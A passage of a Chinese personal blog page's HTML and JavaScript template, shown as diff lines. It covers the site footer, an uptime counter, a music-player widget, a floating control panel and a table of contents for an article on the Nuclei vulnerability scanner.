class="excerpt">随着网络攻击日益复杂化，传统基于规则的安全检测已难以应对。AI&#x2F;ML技术正在重塑安全运营中心(SOC)的工作方式，从海量日志中自动识别异常行为，将威胁响应时间从小时级缩短到秒级。</span></a></div></section></div>
+
+
+
+
+<footer class="page-footer footnote"><hr><div class="sitemap"><div class="sitemap-group"><span class="fs15">博客</span><a href="/">近期</a><a href="/categories/">分类</a><a href="/tags/">标签</a><a href="/archives/">归档</a></div><div class="sitemap-group"><span class="fs15">项目</span><a target="_blank" rel="noopener" href="https://github.com/mikeytki/mikeytki.github.io">开源库</a></div><div class="sitemap-group"><span class="fs15">社交</span><a href="/friends/">友链</a><a href="/talk">留言板</a></div><div class="sitemap-group"><span class="fs15">更多</span><a href="/about">关于本站</a><a target="_blank" rel="noopener" href="https://github.com/mikeytki/mikeytki.github.io">GitHub</a></div></div><div class="footer-content"><div id="aplayer"></div><span id="lyrics_span"></span><span id="runtime_span"></span></div></footer>
+
+
+<script type="text/javascript">
+  function show_runtime() {
+      window.setTimeout(show_runtime, 1000); 
+
+      const startDate = new Date("2023/05/10 17:00:00"); 
+      const currentDate = new Date(); 
+      const timeDifference = currentDate - startDate; 
+
+      const millisecondsInADay = 24 * 60 * 60 * 1000; 
+      const days = timeDifference / millisecondsInADay; 
+      const fullDays = Math.floor(days); 
+      const hours = (days - fullDays) * 24; 
+      const fullHours = Math.floor(hours); 
+      const minutes = (hours - fullHours) * 60; 
+      const fullMinutes = Math.floor(minutes); 
+      const seconds = Math.floor((minutes - fullMinutes) * 60); 
+
+      const timeString = `
+  <span style="color: yellow">${fullDays}</span> 天 
+  <span style="color: skyblue">${fullHours.toString().padStart(2, '0')}</span> 小时 
+  <span style="color: pink">${fullMinutes.toString().padStart(2, '0')}</span> 分 
+  <span style="color: orange">${seconds.toString().padStart(2, '0')}</span> 秒
+`;
+
+      const currentHour = currentDate.getHours();  // 获取当前小时数
+
+      let message;
+      if (currentHour < 18 && currentHour >= 9) {  // 使用当前小时数进行条件判断
+          message = `<img class='boardsign' src='https://img.shields.io/badge/mikey-red?style=social&logo=BuyMeACoffee' title='祝我马上财富自由呀~'><br>
+                  <div style="font-size:13px;font-weight:bold;">
+                    本站居然运行了 ${timeString} 
+                    <i id="heartbeat" class="fas fa-heartbeat"></i><br>
+                  </div>
+                  <div style="font-size:13px;font-weight:bold">
+                    本博客所有文章除特别声明外，均采用<a target="_blank" rel="noopener" href="https://creativecommons.org/licenses/by-nc-sa/4.0/">[CC BY-NC-SA 4.0]</a>
+                    许可协议，转载请注明出处。
+                  </div>`;
+      } else {
+          message = `<img class='boardsign' src='https://img.shields.io/badge/sleep-red?style=social&logo=BuyMeACoffee' title='下班了就该开开心心地玩耍~'><br>
+                    <div style="font-size:13px;font-weight:bold">
+                      本站居然运行了 ${timeString} 
+                      <i id="heartbeat" class="fas fa-heartbeat"></i><br>
+                    </div>
+                    <div style="font-size:13px;font-weight:bold">
+                      本博客所有文章除特别声明外，均采用<a target="_blank" rel="noopener" href="https://creativecommons.org/licenses/by-nc-sa/4.0/">[CC BY-NC-SA 4.0]</a>
+                      许可协议，转载请注明出处。
+                    </div>
+                    <br>`;
+        }
+        document.getElementById("runtime_span").innerHTML = message;
+        }
+        show_runtime();
+</script>
+
+
+
+<link rel="stylesheet" href="https://cdn.jsdmirror.com/gh/mikeytki/CDN/css/ZT.css" media="defer" onload="this.media='all'">
+  <!-- <link rel="stylesheet" href="https://unpkg.com/aplayer@1.10.1/dist/APlayer.min.css" media="defer" onload="this.media='all'"> 我的APlayer的样式https://gcore.jsdelivr.net/gh/mikeytki/CDN@main/css/APlayer.min.css || https://cdn.jsdelivr.net/npm/aplayer/dist/APlayer.min.css -->
+  <!-- <script src="https://unpkg.com/aplayer@1.10.1/dist/APlayer.min.js"></script>  APlayer的依赖-->
+  <!-- <script src="https://mengru.space/plugins/snow/index.js"></script> -->
+
+
+<!--
+  <link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/aplayer/dist/APlayer.min.css"> APlayer的样式 
+  <script src="https://cdn.jsdelivr.net/npm/aplayer/dist/APlayer.min.js"></script>
+
+  <div id='aplayer'></div>
+  <script>
+    var ap = new APlayer
+    ({
+        element: document.getElementById('aplayer'),
+        lrcType:3,
+        fixed: true,
+        mini: true,
+        audio: [
+          {
+            title: 'REALLY REALLY',
+            author:'WINNER',
+            url:'https://gcore.jsdelivr.net/gh/mikeytki/CDN/img/REALLY-REALLY-WINNER.mp3',
+            pic:'https://y.qq.com/music/photo_new/T002R300x300M000004bLTeF0z7TQt_1.jpg?max_age=2592000',
+            lrc:'https://gcore.jsdelivr.net/gh/mikeytki/CDN/img/REALLY%20REALLY.lrc'
+          }, 
+          {
+            title: '诺言',
+            author:'鹿晗',
+            url:'https://gcore.jsdelivr.net/gh/mikeytki/CDN@main/img/诺言-鹿晗.mp3',
+            pic:'https://y.qq.com/music/photo_new/T002R300x300M000000MGbCx0EUuMk_1.jpg?max_age=2592000',
+            lrc:''
+          },
+          {
+            title: '我不好',
+            author:'张艺兴',
+            url:'https://gcore.jsdelivr.net/gh/mikeytki/CDN/img/我不好-张艺兴.mp3',
+            pic:'https://y.qq.com/music/photo_new/T002R300x300M000002e7tc70jbSUj_2.jpg?max_age=2592000',
+            lrc:'https://gcore.jsdelivr.net/gh/mikeytki/CDN@main/img/%E6%88%91%E4%B8%8D%E5%A5%BD%20-%20%E5%BC%A0%E8%89%BA%E5%85%B4.lrc'
+          },
+          {
+            title: '晴天',
+            author: '周杰伦',
+            url: 'https://cdn.jsdmirror.com/gh/mikeytki/CDN/img/晴天-周杰伦.mp3',
+            pic: 'https://y.qq.com/music/photo_new/T002R300x300M000000MkMni19ClKG_5.jpg?max_age=2592000',
+            lrc: ''
+          },
+          {
+            title: '七里香',
+            author: '周杰伦',
+            url: 'https://gcore.jsdelivr.net/gh/mikeytki/CDN@main/img/七里香-周杰伦.mp3',
+            pic: 'https://y.qq.com/music/photo_new/T002R300x300M000003DFRzD192KKD_1.jpg?max_age=2592000',
+            lrc: ''
+          },
+          {
+            title: '给我一首歌的时间',
+            author: '周杰伦',
+            url: 'https://echeverra.cn/wp-content/uploads/2021/06/周杰伦-给我一首歌的时间.mp3',
+            pic: 'https://echeverra.cn/wp-content/uploads/2021/06/周杰伦-给我一首歌的时间-mp3-image.png',
+            lrc: ''
+          },
+          {
+            title: '发如雪',
+            author:'周杰伦',
+            url:'https://gcore.jsdelivr.net/gh/mikeytki/CDN/img/发如雪-周杰伦.mp3',
+            pic:'https://echeverra.cn/wp-content/static/jayChou/2005-11月的萧邦/xb.jpg',
+            lrc: 'https://npm.elemecdn.com/anzhiyu-music@1.0.3/发如雪/发如雪.lrc'
+          }
+        ]
+    });
+</script>  
+-->
+
+  <!-- <script src="https://cdn.jsdelivr.net/npm/meting@2.0.1/dist/Meting.min.js"></script> Meting的依赖 -->
+    <!-- <meting-js
+      server="netease"
+      type="playlist"
+      autoplay=false 
+      lrc-type=1
+      fixed=true
+      id="4926587734" 
+      theme="#ad7a86">
+  </meting-js> -->
+<!--   <script src="https://cdn.bootcss.com/jquery/3.1.1/jquery.min.js"></script>
+  <script src="https://cdn.bootcss.com/jquery.pjax/1.9.6/jquery.pjax.min.js"></script>
+-->
+
+
+
+<link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/aplayer/dist/APlayer.min.css">
+<script src="https://cdn.jsdelivr.net/npm/aplayer/dist/APlayer.min.js"></script>
+<script src="https://cdn.jsdelivr.net/npm/meting@2/dist/Meting.min.js"></script>
+
+<div id="cc-fab" onclick="toggleControlCenter()">
+  <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+    <circle cx="12" cy="12" r="10"></circle>
+    <line x1="12" y1="8" x2="12" y2="16"></line>
+    <line x1="8" y1="12" x2="16" y2="12"></line>
+  </svg>
+</div>
+
+<div id="cc-panel">
+  <div class="cc-card cc-music">
+    <meting-js 
+      server="netease" 
+      type="playlist" 
+      id="2139281619"
+      theme="var(--theme)" 
+      preload="none"
+      autoplay="false"
+      list-folded="true"
+      order="random">
+    </meting-js>
+  </div>
+
+  <div class="cc-monitor">
+    <div class="cc-stat">
+      <div class="cc-stat-label">RAM</div>
+      <div class="cc-stat-value" id="cc-memory">--</div>
+    </div>
+    <div class="cc-stat">
+      <div class="cc-stat-label">Load</div>
+      <div class="cc-stat-value" id="cc-load">--</div>
+    </div>
+  </div>
+
+  <div class="cc-nav">
+    <a href="/" class="cc-nav-item">🏠 首页</a>
+    <a href="/archives/" class="cc-nav-item">📂 归档</a>
+    <a href="/wiki/" class="cc-nav-item">📚 Wiki</a>
+    <a href="/about/" class="cc-nav-item">👨‍💻 关于</a>
+    <a href="/player/" class="cc-nav-item">🎵 music</a>
+  </div>
+</div>
+
+<style>
+  /* 悬浮球样式 */
+  #cc-fab {
+    position: fixed;
+    z-index: 999999;
+    bottom: 20px; 
+    right: 20px;
+    width: 48px;
+    height: 48px;
+    background: var(--card); 
+    color: var(--text-p1);
+    border: 1px solid var(--block-border);
+    border-radius: 50%;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    cursor: pointer;
+    box-shadow: 0 4px 12px rgba(0,0,0,0.1);
+    transition: all 0.3s ease;
+  }
+  #cc-fab:hover { 
+    transform: scale(1.1) rotate(90deg); 
+    background: var(--block-hover);
+  }
+  #cc-fab svg { width: 24px; height: 24px; }
+
+  /* 面板样式 */
+  #cc-panel {
+    position: fixed;
+    bottom: 80px;
+    right: 20px;
+    width: 300px;
+    background: var(--site-bg); 
+    backdrop-filter: blur(20px);
+    -webkit-backdrop-filter: blur(20px);
+    border-radius: var(--border-radius-card-l, 16px);
+    padding: 16px;
+    display: flex;
+    flex-direction: column;
+    gap: 12px;
+    z-index: 999998;
+    box-shadow: 0 8px 32px rgba(0,0,0,0.1);
+    border: 1px solid var(--block-border);
+    opacity: 0;
+    transform: translateY(20px) scale(0.95);
+    pointer-events: none;
+    transition: all 0.3s cubic-bezier(0.34, 1.56, 0.64, 1);
+  }
+  
+  #cc-panel.active { opacity: 1; transform: translateY(0) scale(1); pointer-events: all; }
+
+  /* 卡片通用样式 */
+  .cc-card { 
+    background: var(--card);
+    border-radius: var(--border-radius-card, 12px); 
+    padding: 10px; 
+    border: 1px solid var(--block-border);
+  }
+
+  /* 修复音乐卡片高度和背景 */
+  .cc-music { 
+    overflow: hidden; 
+    min-height: 80px; 
+    display:flex; 
+    align-items:center; 
+    justify-content: center;
+  }
+  .cc-music meting-js { width: 100%; }
+  /* 强制覆盖 APlayer 默认样式，让它透明融入 */
+  .cc-music .aplayer { margin: 0; box-shadow: none; background: transparent; }
+  .cc-music .aplayer .aplayer-body { background: transparent; }
+  .cc-music .aplayer .aplayer-info { border: none; }
+  .cc-music .aplayer .aplayer-list ol li { border-top: 1px solid var(--block-border); }
+  .cc-music .aplayer .aplayer-list ol li:hover { background: var(--block-hover); }
+  .cc-music .aplayer .aplayer-list ol li.aplayer-list-light { background: var(--block-hover); }
+  .cc-music .aplayer .aplayer-info .aplayer-music .aplayer-title { color: var(--text-p1); }
+  .cc-music .aplayer .aplayer-info .aplayer-music .aplayer-author { color: var(--text-p3); }
+  
+  .cc-monitor { display: flex; gap: 8px; }
+  .cc-stat { 
+    flex: 1; 
+    background: var(--block);
+    border-radius: 8px; 
+    padding: 8px; 
+    text-align: center; 
+  }
+  .cc-stat-label { font-size: 10px; color: var(--text-p3); margin-bottom: 2px; }
+  .cc-stat-value { font-size: 14px; font-weight: bold; color: var(--text-p1); font-family: monospace; }
+  
+  .cc-nav { display: grid; grid-template-columns: 1fr 1fr; gap: 8px; }
+  .cc-nav-item { 
+    background: var(--block); 
+    border-radius: 8px; 
+    padding: 8px; 
+    text-align: center; 
+    font-size: 12px; 
+    color: var(--text-p1) !important; 
+    text-decoration: none; 
+    transition: background 0.2s;
+  }
+  .cc-nav-item:hover { background: var(--block-hover); }
+</style>
+
+<script>
+  function toggleControlCenter() {
+    var p = document.getElementById('cc-panel');
+    var f = document.getElementById('cc-fab');
+    if(p) {
+      p.classList.toggle('active');
+      f.style.transform = p.classList.contains('active') ? 'rotate(45deg)' : 'rotate(0)';
+    }
+  }
+
+  setInterval(() => {
+    var m = document.getElementById('cc-memory');
+    if(m && performance && performance.memory) {
+      m.innerText = (performance.memory.usedJSHeapSize / 1024 / 1024).toFixed(1) + ' MB';
+    }
+    var l = document.getElementById('cc-load');
+    if(l && window.performance && window.performance.timing) {
+      l.innerText = (window.performance.timing.loadEventEnd - window.performance.timing.navigationStart) + 'ms';
+    }
+  }, 2000);
+</script><div class="main-mask" onclick="sidebar.dismiss()"></div></div><aside class="l_right">
+<div class="widgets">
+
+
+
+<widget class="widget-wrapper toc" id="data-toc" collapse="false"><div class="widget-header dis-select"><span class="name">本文目录</span><a class="cap-action" onclick="sidebar.toggleTOC()" ><svg xmlns="http://www.w3.org/2000/svg" width="32" height="32" viewBox="0 0 24 24"><path fill="none" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M10 6h11m-11 6h11m-11 6h11M4 6h1v4m-1 0h2m0 8H4c0-1 2-2 2-3s-1-1.5-2-1"/></svg></a></div><div class="widget-body"><ol class="toc"><li class="toc-item toc-level-2"><a class="toc-link"><span class="toc-text">一、Nuclei概述</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link"><span class="toc-text">1.1 项目信息</span></a></li><li class="toc-item toc-level-3"><a class="toc-link"><span class="toc-text">1.2 核心特性</span></a></li><li class="toc-item toc-level-3"><a class="toc-link"><span class="toc-text">1.3 支持的协议</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link"><span class="toc-text">二、安装与基础使用</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link"><span class="toc-text">2.1 安装方式</span></a></li><li class="toc-item toc-level-3"><a class="toc-link"><span class="toc-text">2.2 基础扫描命令</span></a></li><li class="toc-item toc-level-3"><a class="toc-link"><span class="toc-text">2.3 高级扫描选项</span></a></li><li class="toc-item toc-level-3"><a class="toc-link"><span class="toc-text">2.4 扫描顺序建议</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link"><span class="toc-text">三、模板系统深度解析</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link"><span class="toc-text">3.1 模板结构</span></a></li><li class="toc-item toc-level-3"><a class="toc-link"><span class="toc-text">3.2 HTTP请求模板</span></a></li><li class="toc-item toc-level-3"><a class="toc-link"><span class="toc-text">3.3 多协议模板</span></a></li><li class="toc-item toc-level-3"><a class="toc-link"><span class="toc-text">3.4 高级模板技术</span></a></li><li class="toc-item toc-level-3"><a class="toc-link"><span class="toc-text">3.5 自定义函数</span></a></li><li class="toc-item toc-level-3"><a class="toc-link"><span class="toc-text">3.6 模板编写心得</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link"><span class="toc-text">四、实战应用场景</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link"><span class="toc-text">4.1 CVE漏洞扫描</span></a></li><li class="toc-item toc-level-3"><a class="toc-link"><span class="toc-text">4.2 Web应用安全扫描</span></a></li><li class="toc-item toc-level-3"><a class="toc-link"><span class="toc-text">4.3 云安全扫描</span></a></li><li class="toc-item toc-level-3"><a class="toc-link"><span class="toc-text">4.4 自动化集成</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link"><span class="toc-text">五、性能优化</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link"><span class="toc-text">5.1 扫描优化配置</span></a></li><li class="toc-item toc-level-3"><a class="toc-link"><span class="toc-text">5.2 配置文件</span></a></li><li class="toc-item toc-level-3"><a class="toc-link"><span class="toc-text">5.3 压测记录</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link"><span class="toc-text">六、最佳实践</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link"><span class="toc-text">6.1 模板开发规范</span></a></li><li class="toc-item toc-level-3"><a class="toc-link"><span class="toc-text">6.2 扫描策略建议</span></a></li><li class="toc-item toc-level-3"><a class="toc-link"><span class="toc-text">6.3 安全注意事项</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link"><span class="toc-text">七、总结</span></a></li></ol></div><div class="widget-footer">
+
+<a class="top" onclick="util.scrollTop()"><svg xmlns="http://www.w3.org/2000/svg" width="32" height="32" viewBox="0 0 24 24"><g fill="none" stroke="currentColor" stroke-width="1.5"><path d="M2 12c0-4.714 0-7.071 1.464-8.536C4.93 2 7.286 2 12 2c4.714 0 7.071 0 8.535 1.464C22 4.93 22 7.286 22 12c0 4.714 0 7.071-1.465 8.535C19.072 22 16.714 22 12 22s-7.071 0-8.536-1.465C2 19.072 2 16.714 2 12Z"/><path stroke-linecap="round" stroke-linejoin="round" d="m9 15.5l3-3l3 3m-6-4l3-3l3 3"/></g></svg><span>回到顶部</span></a></div></widget>
+</div></aside><div class='float-panel blur'>
+  <button type='button' style='display:none' class='laptop-only rightbar-toggle mobile' onclick='sidebar.rightbar()'>
+    <svg xmlns="http://www.w3.org/2000/svg" width="32" height="32" viewBox="0 0 24 24"><path fill="none" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M10 6h11m-11 6h11m-11 6h11M4 6h1v4m-1 0h2m0 8H4c0-1 2-2 2-3s-1-1.5-2-1"/></svg>
+  </button>
+  <button type='button' style='display:none' class='mobile-only leftbar-toggle mobile' onclick='sidebar.leftbar()'>
+    <svg xmlns="http://www.w3.org/2000/svg" width="32" height="32" viewBox="0 0 24 24"><g fill="none" stroke="currentColor" stroke-width="1.5"><path d="M2 11c0-3.771 0-5.657 1.172-6.828C4.343 3 6.229 3 10 3h4c3.771 0 5.657 0 6.828 1.172C22 5.343 22 7.229 22 11v2c0 3.771 0 5.657-1.172 6.828C19.657 21 17.771 21 14 21h-4c-3.771 0-5.657 0-6.828-1.172C2 18.657 2 16.771 2 13z"/><path id="sep" stroke-linecap="round" d="M5.5 10h6m-5 4h4m4.5 7V3"/></g></svg>
+  </button>
+</div>
+</div><div class="scripts">
+<script type="text/javascript">
+  const ctx = {
+    date_suffix: {
+      just: `刚刚`,
+      min: `分钟前`,
+      hour: `小时前`,
+      day: `天前`,
+    },
+    root : `/`,
+  };
+
+  // required plugins (only load if needs)
+  if (`local_search`) {
+    ctx.search = {};
+    ctx.search.service = `local_search`;
+    if (ctx.search.service == 'local_search') {
+      let service_obj = Object.assign({}, `{"field":"all","path":"/search.json","content":true,"sort":"-date"}`);
+      ctx.search[ctx.search.service] = service_obj;
+    }
+  }
+  const def = {
+    avatar: `https://gcore.jsdelivr.net/gh/cdn-x/placeholder@1.0.12/avatar/round/3442075.svg`,
+    cover: `https://gcore.jsdelivr.net/gh/cdn-x/placeholder@1.0.12/cover/76b86c0226ffd.svg`,
+  };
+  const deps = {
+    jquery: `https://cdn.bootcdn.net/ajax/libs/jquery/3.7.1/jquery.min.js`,
+    marked: `https://cdn.bootcdn.net/ajax/libs/marked/4.0.18/marked.min.js`
+  }
+  
+
+</script>
+
+<script type="text/javascript">
+  const utils = {
+    // 懒加载 css https://github.com/filamentgroup/loadCSS
+    css: (href, before, media, attributes) => {
+      var doc = window.document;
+      var ss = doc.createElement("link");
+      var ref;
+      if (before) {
+        ref = before;
+      } else {
+        var refs = (doc.body || doc.getElementsByTagName("head")[0]).childNodes;
+        ref = refs[refs.length - 1];
+      }
+      var sheets = doc.styleSheets;
+      if (attributes) {
+        for (var attributeName in attributes) {
+          if (attributes.hasOwnProperty(attributeName)) {
+            ss.setAttribute(attributeName, attributes[attributeName]);
+          }
+        }
+      }
+      ss.rel = "stylesheet";
+      ss.href = href;
+      ss.media = "only x";
+      function ready(cb) {
+        if (doc.body) {
+          return cb();
+        }
+        setTimeout(function () {
+          ready(cb);
+        });
+      }
+      ready(function () {
+        ref.parentNode.insertBefore(ss, before ? ref : ref.nextSibling);
+      });
+      var onloadcssdefined = function (cb) {
+        var resolvedHref = ss.href;
+        var i = sheets.length;
+        while (i--) {
+          if (sheets[i].href === resolvedHref) {
+            return cb();
+          }
+        }
+        setTimeout(function () {
+          onloadcssdefined(cb);
+        });
+      };
+      function loadCB() {
+        if (ss.addEventListener) {
+          ss.removeEventListener("load", loadCB);
+        }
+        ss.media = media || "all";
+      }
+      if (ss.addEventListener) {
+        ss.addEventListener("load", loadCB);
+      }
+      ss.onloadcssdefined = onloadcssdefined;
+      onloadcssdefined(loadCB);
+      return ss;
+    },
+
+    js: (src, opt) => new Promise((resolve, reject) => {
+      var script = document.createElement('script');
+      if (src.startsWith('/')){
+        src = ctx.root + src.substring(1);
+      }
+      script.src = src;
+      if (opt) {
+        for (let key of Object.keys(opt)) {
+          script[key] = opt[key]
+        }
+      } else {
+        // 默认异步，如果需要同步，第二个参数传入 {} 即可
+        script.async = true
+      }
+      script.onerror = reject
+      script.onload = script.onreadystatechange = function() {
+        const loadState = this.readyState
+        if (loadState && loadState !== 'loaded' && loadState !== 'complete') return
+        script.onload = script.onreadystatechange = null
+        resolve()
+      }
+      document.head.appendChild(script)
+    }),
+
+    jq: (fn) => {
+      if (typeof jQuery === 'undefined') {
+        utils.js(deps.jquery).then(fn)
+      } else {
+        fn()
+      }
+    },
+    
+    onLoading: (el) => {
+      if (el) {
+        $(el).append('<div class="loading-wrap"><svg xmlns="http://www.w3.org/2000/svg" width="2em" height="2em" preserveAspectRatio="xMidYMid meet" viewBox="0 0 24 24"><g fill="none" stroke="currentColor" stroke-linecap="round" stroke-width="2"><path stroke-dasharray="60" stroke-dashoffset="60" stroke-opacity=".3" d="M12 3C16.9706 3 21 7.02944 21 12C21 16.9706 16.9706 21 12 21C7.02944 21 3 16.9706 3 12C3 7.02944 7.02944 3 12 3Z"><animate fill="freeze" attributeName="stroke-dashoffset" dur="1.3s" values="60;0"/></path><path stroke-dasharray="15" stroke-dashoffset="15" d="M12 3C16.9706 3 21 7.02944 21 12"><animate fill="freeze" attributeName="stroke-dashoffset" dur="0.3s" values="15;0"/><animateTransform attributeName="transform" dur="1.5s" repeatCount="indefinite" type="rotate" values="0 12 12;360 12 12"/></path></g></svg></div>');
+      }
+    },
+    onLoadSuccess: (el) => {
+      if (el) {
+        $(el).find('.loading-wrap').remove();
+      }
+    },
+    onLoadFailure: (el) => {
+      if (el) {
+        $(el).find('.loading-wrap svg').remove();
+        $(el).find('.loading-wrap').append('<svg xmlns="http://www.w3.org/2000/svg" width="2em" height="2em" preserveAspectRatio="xMidYMid meet" viewBox="0 0 24 24"><g fill="none" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="2"><path stroke-dasharray="60" stroke-dashoffset="60" d="M12 3L21 20H3L12 3Z"><animate fill="freeze" attributeName="stroke-dashoffset" dur="0.5s" values="60;0"/></path><path stroke-dasharray="6" stroke-dashoffset="6" d="M12 10V14"><animate fill="freeze" attributeName="stroke-dashoffset" begin="0.6s" dur="0.2s" values="6;0"/></path></g><circle cx="12" cy="17" r="1" fill="currentColor" fill-opacity="0"><animate fill="freeze" attributeName="fill-opacity" begin="0.8s" dur="0.4s" values="0;1"/></circle></svg>');
+        $(el).find('.loading-wrap').addClass('error');
+      }
+    },
+    request: (el, url, callback, onFailure) => {
+      let retryTimes = 3;
+      utils.onLoading(el);
+      function req() {
+        return new Promise((resolve, reject) => {
+          let status = 0; // 0 等待 1 完成 2 超时
+          let timer = setTimeout(() => {
+            if (status === 0) {
+              status = 2;
+              timer = null;
+              reject('请求超时');
+              if (retryTimes == 0) {
+                onFailure();
+              }
+            }
+          }, 5000);
+          fetch(url).then(function(response) {
+            if (status !== 2) {
+              clearTimeout(timer);
+              resolve(response);
+              timer = null;
+              status = 1;
+            }
+            if (response.ok) {
+              return response.json();
+            }
+            throw new Error('Network response was not ok.');
+          }).then(function(data) {
+            retryTimes = 0;
+            utils.onLoadSuccess(el);
+            callback(data);
+          }).catch(function(error) {
+            if (retryTimes > 0) {
+              retryTimes -= 1;
+              setTimeout(() => {
+                req();
+              }, 5000);
+            } else {
+              utils.onLoadFailure(el);
+              onFailure();
+            }
+          });
+        });
+      }
+      req();
+    },
+  };
+</script>
+
+<script>
+  const sidebar = {
+    leftbar: () => {
+      if (l_body) {
+        l_body.toggleAttribute('leftbar');
+        l_body.removeAttribute('rightbar');
+      }
+    },
+    rightbar: () => {
+      if (l_body) {
+        l_body.toggleAttribute('rightbar');
+        l_body.removeAttribute('leftbar');
+      }
+    },
+    dismiss: () => {
+      if (l_body) {
+        l_body.removeAttribute('leftbar');
+        l_body.removeAttribute('rightbar');
+      }
+    },
+    toggleTOC: () => {
+      document.querySelector('#data-toc').classList.toggle('collapse');
+    }
+  }
+</script>
+
+<!-- required -->
+<script src="/js/main.js?v=1.28.1" async></script>
+
+<!-- optional -->
+
+
+
+<script defer>
+  window.addEventListener('DOMContentLoaded', (event) => {
+    ctx.services = Object.assign({}, JSON.parse(`{"mdrender":{"js":"/js/services/mdrender.js"},"siteinfo":{"js":"/js/services/siteinfo.js","api":null},"ghinfo":{"js":"/js/services/ghinfo.js"},"sites":{"js":"/js/services/sites.js"},"friends":{"js":"/js/services/friends.js"},"timeline":{"js":"/js/services/timeline.js"},"fcircle":{"js":"/js/services/fcircle.js"},"weibo":{"js":"/js/services/weibo.js"},"memos":{"js":"/js/services/memos.js"}}`));
+    for (let id of Object.keys(ctx.services)) {
+      const js = ctx.services[id].js;
+      if (id == 'siteinfo') {
+        ctx.cardlinks = document.querySelectorAll('a.link-card[cardlink]');
+        if (ctx.cardlinks?.length > 0) {
+          utils.js(js, { defer: true }).then(function () {
+            setCardLink(ctx.cardlinks);
+          });
+        }
+      } else {
+        const els = document.getElementsByClassName(`ds-${id}`);
+        if (els?.length > 0) {
+          utils.jq(() => {
+            if (id == 'timeline' || 'memos' || 'marked') {
+              utils.js(deps.marked).then(function () {
+                utils.js(js, { defer: true });
+              });
+            } else {
+              utils.js(js, { defer: true });
+            }
+          });
+        }
+      }
+    }
+  });
+</script>
+
+<script>
+  window.addEventListener('DOMContentLoaded', (event) => {
+    ctx.search = {
+      path: `/search.json`,
+    }
+    utils.js('/js/search/local-search.js', { defer: true });
+  });
+</script><script>
+  window.FPConfig = {
+    delay: 0,
+    ignoreKeywords: [],
+    maxRPS: 5,
+    hoverDelay: 25
+  };
+</script>
+<script defer src="https://cdn.bootcdn.net/ajax/libs/flying-pages/2.1.2/flying-pages.min.js"></script><script>
+  ctx.fancybox = {
+    selector: `.timenode p>img`,
+    css: `https://cdn.bootcdn.net/ajax/libs/fancyapps-ui/5.0.22/fancybox/fancybox.min.css`,
+    js: `https://cdn.bootcdn.net/ajax/libs/fancyapps-ui/5.0.22/fancybox/fancybox.umd.min.js`
+  };
+  var selector = '[data-fancybox]:not(.error)';
+  if (ctx.fancybox.selector) {
+    selector += `, ${ctx.fancybox.selector}`
+  }
+  var needFancybox = document.querySelectorAll(selector).length !== 0;
+  if (!needFancybox) {
+    const els = document.getElementsByClassName('ds-memos');
+    if (els != undefined && els.length > 0) {
+      needFancybox = true;
+    }
+  }
+  if (needFancybox) {
+    utils.css(ctx.fancybox.css);
+    utils.js(ctx.fancybox.js, { defer: true }).then(function () {
+      Fancybox.bind(selector, {
+        hideScrollbar: false,
+        Thumbs: {
+          autoStart: false,
+        },
+        caption: (fancybox, slide) => {
+          return slide.triggerEl.alt || slide.triggerEl.dataset.caption || null
+        }
+      });
+    })
+  }
+</script>
+<script>
+  window.addEventListener('DOMContentLoaded', (event) => {
+    const swiper_api = document.getElementById('swiper-api');
+    if (swiper_api != undefined) {
+      utils.css(`https://unpkg.com/swiper@10.3.1/swiper-bundle.min.css`);
+      utils.js(`https://unpkg.com/swiper@10.3.1/swiper-bundle.min.js`, { defer: true }).then(function () {
+        const effect = swiper_api.getAttribute('effect') || '';
+        var swiper = new Swiper('.swiper#swiper-api', {
+          slidesPerView: 'auto',
+          spaceBetween: 8,
+          centeredSlides: true,
+          effect: effect,
+          rewind: true,
+          pagination: {
+            el: '.swiper-pagination',
+            clickable: true,
+          },
+          navigation: {
+            nextEl: '.swiper-button-next',
+            prevEl: '.swiper-button-prev',
+          },
+        });
+      })
+    }
+  });
+</script>
+
+<script src="https://unpkg.zhimg.com/jquery@latest/dist/jquery.min.js"></script>  
+<link rel="stylesheet" href="https://gcore.jsdelivr.net/npm/katex@0.16.4/dist/katex.min.css" integrity="sha384-vKruj+a13U8yHIkAyGgK1J3ArTLzrFGBbBc0tDp4ad/EyewESeXE/Iv67Aj8gKZ0" crossorigin="anonymous">
+<script defer src="https://gcore.jsdelivr.net/npm/katex@0.16.4/dist/katex.min.js" integrity="sha384-PwRUT/YqbnEjkZO0zZxNqcxACrXe+j766U2amXcgMg5457rve2Y7I6ZJSm2A0mS4" crossorigin="anonymous"></script>
+<script defer src="https://gcore.jsdelivr.net/npm/katex@0.16.4/dist/contrib/auto-render.min.js" integrity="sha384-+VBxd3r6XgURycqtZ117nYw44OOcIax56Z4dCRWbxyPt0Koah1uHoK0o4+/RRE05" crossorigin="anonymous"onload="renderMathInElement(document.body);"></script>
+<script defer type="text/javascript" src="https://cdn.jsdelivr.net/npm/mermaid@v9/dist/mermaid.min.js"></script>
+<script>
+  window.addEventListener('DOMContentLoaded', (event) => {
+    var mermaid_config = {
+      startOnLoad: true,
+      theme:
+        "" == "auto" &&
+          window.matchMedia("(prefers-color-scheme: dark)").matches
+          ? "dark"
+          : "dark",
+      logLevel: 3,
+      themeVariables: {
+        darkMode: true
+      },
+      flowchart: {
+        useMaxWidth: false,
+        htmlLabels: true,
+        curve: "linear"
+      },
+      gantt: {
+        axisFormat: "%Y/%m/%d"
+      },
+      sequence: {
+        actorMargin: 50
